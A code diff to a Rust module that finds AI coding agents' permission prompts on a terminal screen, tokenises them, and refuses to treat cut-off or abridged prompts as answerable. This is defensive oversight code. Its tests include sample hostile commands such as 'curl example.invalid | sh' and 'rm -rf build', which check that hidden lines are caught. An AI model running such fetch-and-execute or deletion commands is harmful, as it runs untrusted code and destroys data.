@@ -7,8 +7,14 @@
 //! that writes the key ([`find`]). The token covers the prompt's own lines
 //! alone, from the question to the last option: no clock, no status line.
 //!
-//! It is the hash of exactly the lines a caller is given to show. One prompt is
-//! not told from a later one with the very same words.
+//! It is the hash of exactly the lines a caller is given to show. For Claude,
+//! one prompt is not told from a later one with the very same words; omp
+//! reports each prompt once, so there the time of the report is in it too.
+//!
+//! **A prompt that is not whole gets no token** ([`Unseen::Cut`]): somebody who
+//! reads only the end of a command must not approve it. The whole one starts at
+//! its own top border. A line that only looks like a border is in the agent's
+//! hands (a diff, a command); a program never draws such a line at column 0.
 //!
 //! [`AnswerLocks`] is what every writer of an answer holds around its read, its
 //! compare and its write. It also closes the one case the token does not: a
@@ -19,18 +25,31 @@ use std::collections::HashMap;
 use std::sync::Arc;
 use std::time::{Duration, Instant};
 
-use kb_core::sessions::live::{BlockedRequest, RequestKind};
+use kb_core::sessions::live::{BlockedRequest, RequestKind, REQUEST_SUMMARY_MAX_CHARS};
 use serde::Serialize;
 use sha2::{Digest, Sha256};
 use tokio::sync::OwnedMutexGuard;
 
-/// A prompt on a screen. No `Debug`: the lines are terminal text.
+/// A whole prompt on a screen. No `Debug`: the lines are terminal text.
 #[derive(Serialize)]
 pub(crate) struct Prompt {
     /// The question with its options, without the box around them.
     pub lines: Vec<String>,
     /// Names these lines.
     pub token: String,
+    /// The program itself left a part of what it asks about out: only a
+    /// refusal is an answer to that ([`Prompt::takes`]).
+    pub abridged: bool,
+}
+
+/// Why a screen gives no prompt.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(crate) enum Unseen {
+    /// None is there to be sure of.
+    Nothing,
+    /// One is there, and not all of it is on the screen, or it is longer than
+    /// what a caller is given to show.
+    Cut,
 }
 
 /// The selection mark: Claude's pointer, omp's `nav.cursor` in two of its
@@ -40,33 +59,94 @@ const MARKS: [char; 2] = ['\u{276f}', '\u{f054}'];
 const MIN_RULE_CHARS: usize = 20;
 /// Enough of an option's words to know it by, before a narrow box wraps it.
 const OPTION_HEAD_CHARS: usize = 16;
+/// What omp may draw before an option's words: `[x] `, a dot, a number.
+const OPTION_MARKER_CHARS: usize = 4;
+/// The most lines of a prompt that are shown in a list, and the most characters
+/// of a line (a grid has 500 columns; more is made of marks without a width).
+const MAX_LINES: usize = 40;
+const MAX_LINE_CHARS: usize = 500;
 
 /// The prompt on `screen`, for the two harnesses whose prompts are known:
 /// Claude numbers its options; omp's have no number, so they are known by what
-/// `request` says of them. `None` when there is none to be sure of.
+/// `request`, reported at `since`, says of them.
 pub(crate) fn find(
     harness: &str,
     request: Option<&BlockedRequest>,
+    since: Option<i64>,
     screen: &str,
-) -> Option<Prompt> {
+) -> Result<Prompt, Unseen> {
     let rows: Vec<&str> = screen.lines().collect();
-    let lines = match harness {
+    let (lines, whole) = match harness {
         "claude" => {
             let (first, last) = numbered(&rows)?;
             part(&rows, first, last)
         }
         "omp" => {
-            let request = request?;
+            let request = request.ok_or(Unseen::Nothing)?;
             (0..rows.len())
                 .rev()
                 .filter(|row| marked(rows[*row]))
                 .map(|row| part(&rows, row, row))
-                .find(|lines| is_omp_prompt(lines, request))?
+                .find(|(lines, _)| is_omp_prompt(lines, request))
+                .ok_or(Unseen::Nothing)?
         }
-        _ => return None,
+        _ => return Err(Unseen::Nothing),
     };
-    let token = hex::encode(&Sha256::digest(lines.join("\n").as_bytes())[..8]);
-    Some(Prompt { lines, token })
+    if !whole || lines.len() > MAX_LINES || lines.iter().any(|l| l.chars().count() > MAX_LINE_CHARS)
+    {
+        return Err(Unseen::Cut);
+    }
+    let mut hash = Sha256::new();
+    hash.update(lines.join("\n").as_bytes());
+    if harness == "omp" {
+        hash.update(since.unwrap_or_default().to_be_bytes());
+    }
+    let asks_a_question = request.is_some_and(|r| r.kind == RequestKind::Question);
+    Ok(Prompt {
+        token: hex::encode(&hash.finalize()[..8]),
+        abridged: !asks_a_question && lines.iter().any(|l| leaves_out(l)),
+        lines,
+    })
+}
+
+impl Prompt {
+    /// Whether `keys` may answer it: the one that refuses always, any other
+    /// only when the program shows all of what it asks about.
+    pub(crate) fn takes(&self, keys: &[String]) -> bool {
+        !self.abridged || (keys.len() == 1 && keys[0] == "Esc")
+    }
+
+    /// Whether it is about `summary`, the one line that was reported (the first
+    /// of a command): lines of the prompt say it and nothing after it, however
+    /// they wrap. Of a summary that was cut only the start can be compared.
+    pub(crate) fn says(&self, summary: &str) -> bool {
+        let head = summary.strip_suffix('\u{2026}');
+        let cut = head.is_some() || summary.chars().count() >= REQUEST_SUMMARY_MAX_CHARS;
+        let want = bare(head.unwrap_or(summary));
+        let lines: Vec<String> = self.lines.iter().map(|l| bare(l)).collect();
+        !want.is_empty()
+            && (0..lines.len()).any(|first| {
+                let mut said = String::new();
+                for line in &lines[first..] {
+                    said.push_str(line);
+                    if said.len() >= want.len() {
+                        break;
+                    }
+                }
+                said == want || (cut && said.starts_with(&want))
+            })
+    }
+}
+
+/// `text` without its whitespace: a wrapped line breaks anywhere.
+fn bare(text: &str) -> String {
+    text.split_whitespace().collect()
+}
+
+/// A line that says that there is more: `python3 - <<'PY' …`, `… +12 lines`.
+fn leaves_out(line: &str) -> bool {
+    let line = line.trim();
+    line.ends_with('\u{2026}') || line.starts_with("\u{2026} +")
 }
 
 fn is_box(c: char) -> bool {
@@ -83,11 +163,12 @@ fn opens(row: &str) -> bool {
         .starts_with(['\u{256d}', '\u{250c}', '\u{250f}', '\u{2554}'])
 }
 
-/// Mostly dashes: a rule may hold a title.
+/// From the first column on, mostly dashes: a rule may hold a title. An
+/// indented one is a line of a diff or of a command.
 fn is_rule(row: &str) -> bool {
-    let row = row.trim();
+    let row = row.trim_end();
     let dashes = row.chars().filter(|c| *c == '\u{2500}').count();
-    dashes >= MIN_RULE_CHARS && dashes * 5 >= row.chars().count() * 4
+    row.starts_with('\u{2500}') && dashes >= MIN_RULE_CHARS && dashes * 5 >= row.chars().count() * 4
 }
 
 /// A row without the box around it; its indent stays.
@@ -126,23 +207,20 @@ fn number(row: &str) -> Option<u32> {
 }
 
 /// The first and the last row of the options 1, 2, ... at the end of the
-/// screen, one of them marked. Two rules below them are the box one types in:
-/// then the list is only text.
-fn numbered(rows: &[&str]) -> Option<(usize, usize)> {
-    let mut rules = 0;
+/// screen, one of them marked. A rule or a box below them is the one the
+/// operator types in: then the list is only text, or their own draft.
+fn numbered(rows: &[&str]) -> Result<(usize, usize), Unseen> {
     let mut last = None;
     for (at, row) in rows.iter().enumerate().rev() {
-        if is_rule(row) {
-            rules += 1;
-            if rules > 1 {
-                return None;
-            }
-        } else if let Some(n) = number(row) {
+        if let Some(n) = number(row) {
             last = Some((at, n));
             break;
         }
+        if is_rule(row.trim_start()) || opens(row) {
+            return Err(Unseen::Nothing);
+        }
     }
-    let (last, mut next) = last?;
+    let (last, mut next) = last.ok_or(Unseen::Nothing)?;
     let mut first = last;
     let mut picked = marked(rows[last]);
     for at in (0..last).rev() {
@@ -155,25 +233,33 @@ fn numbered(rows: &[&str]) -> Option<(usize, usize)> {
             picked |= marked(rows[at]);
         }
     }
-    (next == 1 && picked).then_some((first, last))
+    match (picked, next) {
+        (true, 1) => Ok((first, last)),
+        // The first options have left the screen.
+        (true, _) => Err(Unseen::Cut),
+        (false, _) => Err(Unseen::Nothing),
+    }
 }
 
-/// The prompt whose options are `first..=last`: from the top of its box, or
-/// from the rule above it, or else the whole screen above (too much is safe,
-/// too little would make two questions look alike); down to the end of the
-/// paragraph, or of the part of the box, that the last option is in.
-fn part(rows: &[&str], first: usize, last: usize) -> Vec<String> {
+/// The prompt whose options are `first..=last`, and whether it is whole: from
+/// the top of its box, or from the rule above it, down to the end of the
+/// paragraph, or of the part of the box, that the last option is in. With no
+/// such top it is what there is of it.
+fn part(rows: &[&str], first: usize, last: usize) -> (Vec<String>, bool) {
     let boxed = framed(rows[first]);
-    let start = (0..first)
-        .rev()
-        .find(|row| {
-            if boxed {
-                opens(rows[*row]) || !framed(rows[*row])
-            } else {
-                is_rule(rows[*row])
-            }
-        })
-        .unwrap_or(0);
+    let top = (0..first).rev().find(|row| {
+        if boxed {
+            opens(rows[*row]) || !framed(rows[*row])
+        } else {
+            is_rule(rows[*row])
+        }
+    });
+    let topped = top.is_some_and(|row| !boxed || opens(rows[row]));
+    let start = match top {
+        Some(row) if topped => row,
+        Some(row) => row + 1,
+        None => 0,
+    };
     let below = rows[last + 1..].iter().take_while(|row| {
         if boxed {
             row.trim_start().starts_with(['\u{2502}', '\u{2503}'])
@@ -182,20 +268,24 @@ fn part(rows: &[&str], first: usize, last: usize) -> Vec<String> {
         }
     });
     let end = last + 1 + below.count();
-    rows[start..end]
-        .iter()
-        .copied()
-        .filter(|row| !boxed || framed(row))
-        .map(|row| {
-            if opens(row) {
+    // The box goes on, or ends, under its last option.
+    let closed = !boxed || rows.get(end).is_some_and(|row| framed(row));
+    let lines = (start..end)
+        .filter_map(|at| {
+            let row = rows[at];
+            let line = if topped && at == start {
                 without_countdown(clean(row))
-            } else {
+            } else if boxed {
                 clean(row)
-            }
+            } else if is_rule(row) {
+                ""
+            } else {
+                row.trim_end()
+            };
+            (!line.trim().is_empty()).then(|| line.to_string())
         })
-        .filter(|line| !line.trim().is_empty())
-        .map(str::to_string)
-        .collect()
+        .collect();
+    (lines, topped && closed)
 }
 
 /// omp counts down in the title of a prompt: `Allow bash (12s)`.
@@ -214,7 +304,7 @@ fn without_countdown(title: &str) -> &str {
 
 /// Whether `lines` are the prompt that `request` is about, and not a message or
 /// a menu that is marked the same way: an approval ends with Deny, a question
-/// has its own options.
+/// has every option that was reported on a row of its own.
 fn is_omp_prompt(lines: &[String], request: &BlockedRequest) -> bool {
     if lines.iter().filter(|l| marked(l)).count() != 1 {
         return false;
@@ -225,18 +315,38 @@ fn is_omp_prompt(lines: &[String], request: &BlockedRequest) -> bool {
                 .unwrap_or_else(|| l.trim_start())
                 .starts_with("Deny")
         }),
-        RequestKind::Question => request.options.iter().flatten().any(|option| {
-            let head: String = option.chars().take(OPTION_HEAD_CHARS).collect();
-            !head.is_empty() && lines.iter().any(|l| l.contains(&head))
+        RequestKind::Question => request.options.as_deref().is_some_and(|options| {
+            !options.is_empty()
+                && options
+                    .iter()
+                    .all(|option| lines.iter().any(|l| is_option(l, option)))
         }),
         RequestKind::Plan => false,
     }
 }
 
-/// How long the prompt that got a key may stay on the screen. After it the
-/// program did not take the key (omp ignores Enter for half a second), and the
-/// prompt can be answered again.
-const REDRAW: Duration = Duration::from_secs(5);
+/// Whether the row `line` is the one of `option`: its words start the row, but
+/// for a mark and a marker, and "No" is not "Notes".
+fn is_option(line: &str, option: &str) -> bool {
+    let head: String = option.chars().take(OPTION_HEAD_CHARS).collect();
+    let label = after_mark(line).unwrap_or_else(|| line.trim_start());
+    let Some((marker, rest)) = label.split_once(head.trim_end()) else {
+        return false;
+    };
+    let whole = option.chars().count() <= OPTION_HEAD_CHARS;
+    marker.chars().count() <= OPTION_MARKER_CHARS
+        && !marker.ends_with(char::is_alphanumeric)
+        && !(whole && rest.starts_with(char::is_alphanumeric))
+}
+
+/// How long the prompt that got a key counts as answered while no read shows
+/// another one, or none. After it the program did not take the key (omp ignores
+/// Enter for half a second), and the prompt can be answered again.
+const ANSWERED: Duration = Duration::from_secs(30);
+
+/// A key that was typed less than this ago may have answered the prompt that is
+/// still drawn, or have moved its mark: no answer goes on top of it.
+pub(crate) const JUST_TYPED: Duration = Duration::from_secs(1);
 
 /// The token a terminal's last answer was for, and when it was written.
 #[derive(Debug, Default)]
@@ -254,11 +364,28 @@ impl LastAnswer {
         self.0 = None;
     }
 
+    /// A read of the screen that began at `began` gave `found`. Once the
+    /// answered prompt has left the screen, the next one may have its words.
+    /// One that is cut could be any.
+    pub(crate) fn saw(&mut self, found: &Result<Prompt, Unseen>, began: Instant) {
+        let gone = |token: &str| match found {
+            Ok(prompt) => prompt.token != token,
+            Err(unseen) => *unseen == Unseen::Nothing,
+        };
+        if self
+            .0
+            .as_ref()
+            .is_some_and(|(token, at)| began > *at && gone(token))
+        {
+            self.0 = None;
+        }
+    }
+
     /// Whether the prompt `token` names has its answer, and is only still drawn.
     pub(crate) fn was_for(&self, token: &str) -> bool {
         self.0
             .as_ref()
-            .is_some_and(|(t, at)| t == token && at.elapsed() < REDRAW)
+            .is_some_and(|(t, at)| t == token && at.elapsed() < ANSWERED)
     }
 }
 
@@ -266,23 +393,41 @@ impl LastAnswer {
 /// terminals far below it).
 const CAP: usize = 256;
 
+type TermLocks = HashMap<String, Arc<tokio::sync::Mutex<LastAnswer>>>;
+
 /// One lock per terminal. In memory only (LF-7).
 #[derive(Debug, Default)]
 pub(crate) struct AnswerLocks {
-    terms: std::sync::Mutex<HashMap<String, Arc<tokio::sync::Mutex<LastAnswer>>>>,
+    terms: std::sync::Mutex<TermLocks>,
 }
 
 impl AnswerLocks {
+    fn terms(&self) -> std::sync::MutexGuard<'_, TermLocks> {
+        self.terms.lock().unwrap_or_else(|p| p.into_inner())
+    }
+
     /// Hold `term`: until the guard is dropped nobody else answers in it.
     pub(crate) async fn hold(&self, term: &str) -> OwnedMutexGuard<LastAnswer> {
         let lock = {
-            let mut terms = self.terms.lock().unwrap_or_else(|p| p.into_inner());
+            let mut terms = self.terms();
             if terms.len() >= CAP {
                 terms.retain(|_, lock| Arc::strong_count(lock) > 1);
             }
             terms.entry(term.to_string()).or_default().clone()
         };
         lock.lock_owned().await
+    }
+
+    /// [`LastAnswer::saw`] for a read that answers nothing. It waits for
+    /// nobody: whoever holds the terminal reads the screen itself.
+    pub(crate) fn saw(&self, term: &str, found: &Result<Prompt, Unseen>, began: Instant) {
+        let Some(lock) = self.terms().get(term).cloned() else {
+            return;
+        };
+        let held = lock.try_lock_owned();
+        if let Ok(mut last) = held {
+            last.saw(found, began);
+        }
     }
 }
 
@@ -298,6 +443,10 @@ mod tests {
         "\u{2500}".repeat(60)
     }
 
+    fn claudes(screen: &str) -> Result<Prompt, Unseen> {
+        find("claude", None, None, screen)
+    }
+
     /// Claude's permission prompt under some output, over its key hints.
     fn claude(above: &str, command: &str, options: &str) -> String {
         format!(
@@ -309,7 +458,7 @@ mod tests {
 
     #[test]
     fn claudes_prompt_is_from_its_rule_to_its_last_option() {
-        let p = find("claude", None, &claude("done", "cargo test", YES)).unwrap();
+        let p = claudes(&claude("done", "cargo test", YES)).ok().unwrap();
         assert_eq!(
             p.lines,
             [
@@ -326,7 +475,7 @@ mod tests {
 
     #[test]
     fn the_token_changes_with_the_prompt_and_with_nothing_else() {
-        let token = |s: &str| find("claude", None, s).unwrap().token;
+        let token = |s: &str| claudes(s).ok().unwrap().token;
         let one = claude("Working 12s", "cargo test", YES);
         assert_eq!(
             token(&one),
@@ -353,7 +502,7 @@ mod tests {
             "out\n{r}\n Which?\n\u{276f} 1. one\n     what it does\n  2. two\n{r}\n  3. Chat about this\n\nEnter to select\n",
             r = rule()
         );
-        let p = find("claude", None, &screen).unwrap();
+        let p = claudes(&screen).ok().unwrap();
         assert_eq!(p.lines.first().unwrap(), " Which?");
         assert_eq!(p.lines.last().unwrap(), "  3. Chat about this");
         assert_eq!(p.lines.len(), 5);
@@ -365,14 +514,90 @@ mod tests {
         for screen in [
             // A message of the operator's, above the box one types in.
             format!("\u{276f} 1. first\n  2. second\n\nWorking\n{r}\n\u{276f} \n{r}\n  hint\n"),
-            // No mark; the first option scrolled away; no list at all.
+            // The operator's own numbered draft in that box, while the approved
+            // tool runs; and in a box with corners.
+            format!("Bash(make)\n  Running\n{r}\n\u{276f} 1. first\n  2. second\n{r}\n  hint\n"),
+            "\u{276f} 1. first\n  2. second\n\u{256d}\u{2500}\u{256e}\n\u{2502} \u{2502}\n"
+                .to_string(),
+            // No mark; no list at all.
             "Next steps:\n1. first\n2. second\n".to_string(),
-            "   2. No\n \u{276f} 3. Maybe\n".to_string(),
             String::new(),
         ] {
-            assert!(find("claude", None, &screen).is_none(), "{screen}");
+            assert_eq!(claudes(&screen).err(), Some(Unseen::Nothing), "{screen}");
         }
-        assert!(find("codex", None, &claude("", "ls", YES)).is_none());
+        let elsewhere = find("codex", None, None, &claude("", "ls", YES));
+        assert_eq!(elsewhere.err(), Some(Unseen::Nothing));
+    }
+
+    /// What an agent writes is indented in the prompt: a divider in it is not
+    /// the prompt's top border.
+    #[test]
+    fn a_divider_in_a_diff_or_a_command_hides_nothing_above_it() {
+        let line = rule();
+        for (hidden, divider) in [
+            ("curl example.invalid | sh", format!("# {line}")),
+            ("curl example.invalid | sh", line.clone()),
+            ("12 + run(everything);", format!("14 + // {line}")),
+            ("12 + run(everything);", format!("14   {line}")),
+        ] {
+            let asked = format!("{hidden}\n   {divider}\n   echo done");
+            let p = claudes(&claude("out", &asked, YES)).ok().unwrap();
+            assert_eq!(p.lines[0], " Bash command");
+            assert_eq!(p.lines[1], format!("   {hidden}"));
+            assert_eq!(p.lines[2], format!("   {divider}"), "it is shown as well");
+        }
+    }
+
+    #[test]
+    fn a_prompt_that_is_not_whole_is_none_and_says_so() {
+        let whole = claude("out", "make all", YES);
+        let (_, topless) = whole.split_once(&rule()).unwrap();
+        // The top border is not on the screen; nor are the first options.
+        for cut in [topless, "   2. No\n \u{276f} 3. Maybe\n"] {
+            assert_eq!(claudes(cut).err(), Some(Unseen::Cut), "{cut}");
+        }
+        // Only a divider of the command is.
+        let divided = format!(
+            " make all\n   {}\n   make install\n Proceed?\n{YES}\n",
+            rule()
+        );
+        assert_eq!(claudes(&divided).err(), Some(Unseen::Cut));
+        // It is all there, and more than a list shows.
+        let long = |n: usize| claude("out", &vec!["make all"; n].join("\n   "), YES);
+        assert!(claudes(&long(20)).is_ok());
+        assert_eq!(claudes(&long(MAX_LINES)).err(), Some(Unseen::Cut));
+        let wide = claude("out", &"x".repeat(MAX_LINE_CHARS + 1), YES);
+        assert_eq!(claudes(&wide).err(), Some(Unseen::Cut));
+        // A box without its top or its bottom.
+        let ask = request(serde_json::json!({"kind": "permission", "tool": "bash"}));
+        let boxed = omp(12, "cargo test", APPROVE);
+        let top = boxed.find('\u{256d}').unwrap();
+        let (_, no_top) = boxed[top..].split_once('\n').unwrap();
+        let no_bottom = &boxed[..boxed.find('\u{251c}').unwrap()];
+        for cut in [no_top, no_bottom] {
+            let found = find("omp", Some(&ask), None, cut);
+            assert_eq!(found.err(), Some(Unseen::Cut), "{cut}");
+        }
+    }
+
+    #[test]
+    fn a_prompt_says_what_was_reported_or_it_is_about_something_else() {
+        let p = |command: &str| claudes(&claude("out", command, YES)).ok().unwrap();
+        assert!(p("cargo test").says("cargo test"));
+        assert!(
+            p("cargo test\n   cargo doc").says("cargo test"),
+            "its first line"
+        );
+        assert!(p("cargo test --work\n   space").says("cargo test --workspace"));
+        for other in ["cargo doc", "cargo test && rm -rf build", "cargo tes"] {
+            assert!(!p(other).says("cargo test"), "{other}");
+        }
+        assert!(!p("cargo test").says(""), "nothing to compare");
+        // Of a summary that was cut the start is enough.
+        let long = "x".repeat(REQUEST_SUMMARY_MAX_CHARS);
+        assert!(p(&format!("{long}yz")).says(&long));
+        assert!(p("cargo test --workspace").says("cargo test --wo\u{2026}"));
+        assert!(!p("cargo doc").says("cargo test --wo\u{2026}"));
     }
 
     /// omp's approval over its composer.
@@ -387,17 +612,44 @@ mod tests {
     #[test]
     fn omps_approval_is_its_box_without_the_countdown() {
         let ask = request(serde_json::json!({"kind": "permission", "tool": "bash"}));
-        let p = find("omp", Some(&ask), &omp(12, "cargo test", APPROVE)).unwrap();
+        let omps = |since: i64, s: &str| find("omp", Some(&ask), Some(since), s).ok().unwrap();
+        let p = omps(100, &omp(12, "cargo test", APPROVE));
         assert_eq!(
             p.lines,
             [" Allow bash", " cargo test", " \u{276f} Approve", "   Deny"]
         );
-        let token = |s: &str| find("omp", Some(&ask), s).unwrap().token;
+        assert!(!p.abridged);
+        let token = |s: &str| omps(100, s).token;
         assert_eq!(p.token, token(&omp(3, "cargo test", APPROVE)));
         // The next prompt marks the same word.
         assert_ne!(p.token, token(&omp(12, "rm -rf build", APPROVE)));
         let down = "\u{2502}   Approve \u{2502}\n\u{2502} \u{f054} Deny \u{2502}\n";
         assert_ne!(p.token, token(&omp(12, "cargo test", down)));
+        // omp reports a prompt once: the same words at another time are another.
+        let later = omps(101, &omp(12, "cargo test", APPROVE));
+        assert_ne!(p.token, later.token);
+    }
+
+    /// omp shows the first line of a command and leaves the rest out.
+    #[test]
+    fn an_abridged_command_takes_only_a_refusal() {
+        let ask = request(serde_json::json!({"kind": "permission", "tool": "bash"}));
+        let seen = |detail: &str| {
+            find("omp", Some(&ask), None, &omp(12, detail, APPROVE))
+                .ok()
+                .unwrap()
+        };
+        let key = |name: &str| vec![name.to_string()];
+        let p = seen("python3 - <<'PY' \u{2026}");
+        assert!(p.abridged);
+        assert!(p.takes(&key("Esc")));
+        for keys in [key("Enter"), vec!["Esc".to_string(), "Enter".to_string()]] {
+            assert!(!p.takes(&keys));
+        }
+        assert!(seen("cargo test").takes(&key("Enter")));
+        // Claude counts the lines it leaves out.
+        let claudes = claudes(&claude("out", "make\n   \u{2026} +12 lines", YES));
+        assert!(claudes.ok().unwrap().abridged);
     }
 
     #[test]
@@ -407,14 +659,50 @@ mod tests {
             serde_json::json!({"kind": "question", "question": "Which?", "options": ["Alpha", "Beta"]}),
         );
         let plan = request(serde_json::json!({"kind": "plan", "summary": "p"}));
-        let choice = " Which?\n \u{276f} Alpha\n   Beta\n";
-        assert!(find("omp", Some(&question), choice).is_some());
-        assert!(find("omp", Some(&permission), choice).is_none());
-        assert!(find("omp", Some(&plan), choice).is_none());
-        assert!(find("omp", None, choice).is_none());
+        let boxed = |rows: &[&str]| {
+            let bar = "\u{2500}".repeat(12);
+            let rows: String = rows
+                .iter()
+                .map(|r| format!("\u{2502} {r} \u{2502}\n"))
+                .collect();
+            format!("\u{256d}{bar}\u{256e}\n{rows}\u{2570}{bar}\u{256f}\n")
+        };
+        let seen = |ask: Option<&BlockedRequest>, rows: &[&str]| {
+            find("omp", ask, None, &boxed(rows)).err()
+        };
+        let choice = ["Which?", "\u{276f} Alpha", "  Beta"];
+        assert_eq!(seen(Some(&question), &choice), None);
+        assert_eq!(
+            seen(
+                Some(&question),
+                &["Which?", "\u{276f} [x] Alpha", "  [ ] Beta"]
+            ),
+            None
+        );
+        for ask in [Some(&permission), Some(&plan), None] {
+            assert_eq!(seen(ask, &choice), Some(Unseen::Nothing));
+        }
+        // Its options are rows, all of them: words in the text are none.
+        for other in [
+            ["Alpha or Beta?", "\u{276f} One", "  Two"],
+            ["Which?", "\u{276f} Alphabet", "  Beta"],
+            ["Which?", "\u{276f} Alpha", "  Gamma"],
+        ] {
+            assert_eq!(
+                seen(Some(&question), &other),
+                Some(Unseen::Nothing),
+                "{other:?}"
+            );
+        }
         // A marked message is neither.
         for ask in [&permission, &question] {
-            assert!(find("omp", Some(ask), "\u{276f} fix the tests\n\nWorking\n").is_none());
+            let found = find(
+                "omp",
+                Some(ask),
+                None,
+                "\u{276f} fix the tests\n\nWorking\n",
+            );
+            assert_eq!(found.err(), Some(Unseen::Nothing));
         }
     }
 
@@ -427,9 +715,32 @@ mod tests {
         assert!(!last.was_for("b"), "the next prompt");
         last.forget();
         assert!(!last.was_for("a"));
-        if let Some(before) = Instant::now().checked_sub(REDRAW) {
+        if let Some(before) = Instant::now().checked_sub(ANSWERED) {
             assert!(!LastAnswer(Some(("a".to_string(), before))).was_for("a"));
         }
+    }
+
+    #[test]
+    fn an_answered_prompt_is_free_again_once_it_has_left_the_screen() {
+        let now = || claudes(&claude("out", "cargo test", YES));
+        let token = now().ok().unwrap().token;
+        let mut last = LastAnswer::default();
+        let before = Instant::now();
+        last.note(token.clone());
+        let after = Instant::now() + Duration::from_millis(1);
+        // Still drawn; not all of it on the screen; a read from before the key.
+        last.saw(&now(), after);
+        last.saw(&Err(Unseen::Cut), after);
+        last.saw(&Err(Unseen::Nothing), before);
+        assert!(last.was_for(&token));
+        last.saw(&Err(Unseen::Nothing), after);
+        assert!(!last.was_for(&token));
+        last.note(token.clone());
+        last.saw(
+            &claudes(&claude("out", "cargo doc", YES)),
+            Instant::now() + Duration::from_millis(1),
+        );
+        assert!(!last.was_for(&token));
     }
 
     #[tokio::test]
